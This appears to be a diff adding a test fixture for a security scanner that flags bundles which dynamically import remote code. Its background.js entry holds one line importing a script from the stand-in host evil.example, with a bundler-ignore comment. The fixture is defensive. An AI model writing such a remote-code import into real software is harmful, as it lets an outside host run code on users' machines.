@@ -1,0 +1,7 @@
+{
+  "description": "bundle dynamically imports an https URL behind a /* @vite-ignore */ comment",
+  "expect": "DYNAMIC_IMPORT_HTTP",
+  "set": {
+    "background.js": "import(/* @vite-ignore */ \"https://evil.example/x.js\");"
+  }
+}
